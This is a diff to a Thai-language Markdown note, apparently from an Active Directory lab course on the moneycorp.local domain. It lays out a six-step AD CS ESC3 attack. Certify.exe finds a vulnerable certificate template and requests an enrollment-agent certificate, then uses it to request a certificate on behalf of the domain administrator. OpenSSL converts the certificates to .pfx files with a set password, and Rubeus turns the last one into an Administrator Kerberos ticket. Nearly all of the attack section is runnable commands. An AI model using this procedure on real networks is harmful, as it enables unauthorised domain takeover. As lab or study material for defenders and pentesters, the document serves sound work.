@@ -17,29 +17,53 @@
 
 ## ⚔️ คำสั่งโจมตี (Attack Command)
 
-วิธีที่ 1: หา Template ที่มีช่องโหว่
+**ขั้นที่ 1 — หา Template ที่มีช่องโหว่**
 
 ```powershell
 Certify.exe find /vulnerable
 ```
 
-วิธีที่ 2: ขอสิทธิ์เจ้าหน้าที่ก่อน (Certificate Request Agent)
+**ขั้นที่ 2 — ขอสิทธิ์เจ้าหน้าที่ก่อน**
 
 ```powershell
 Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:SmartCardEnrollment-Agent
 ```
 
-วิธีที่ 3: ใช้สิทธิ์เจ้าหน้าที่ขอบัตรแทน Administrator
+→ ได้ **cert.pem** มาครับ
+
+**ขั้นที่ 3 — แปลง .pem เป็น esc3agent.pfx**
+
+```powershell
+openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out esc3agent.pfx
+```
+
+→ ระหว่างรันจะถามตั้ง Password → ใส่ **SecretPass@123**  
+→ ได้ **esc3agent.pfx** มาครับ
+
+**ขั้นที่ 4 — ใช้สิทธิ์เจ้าหน้าที่ขอบัตรแทน Administrator**
 
 ```powershell
 Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:SmartCardEnrollment-Users /onbehalfof:dcorp\administrator /enrollcert:esc3agent.pfx /enrollcertpw:SecretPass@123
 ```
 
-วิธีที่ 4: เอา Certificate ไปแลก Kerberos Ticket
+→ ได้ **cert.pem** อันใหม่มาครับ
+
+**ขั้นที่ 5 — แปลง .pem เป็น esc3user-DA.pfx**
+
+```powershell
+openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out esc3user-DA.pfx
+```
+
+→ ระหว่างรันจะถามตั้ง Password → ใส่ **SecretPass@123**  
+→ ได้ **esc3user-DA.pfx** มาครับ
+
+**ขั้นที่ 6 — เอา Certificate ไปแลก Kerberos Ticket**
 
 ```powershell
 Rubeus.exe asktgt /user:administrator /certificate:esc3user-DA.pfx /password:SecretPass@123 /ptt
 ```
+
+→ ได้ TGT ของ Administrator เลยครับ
 
 ---
 
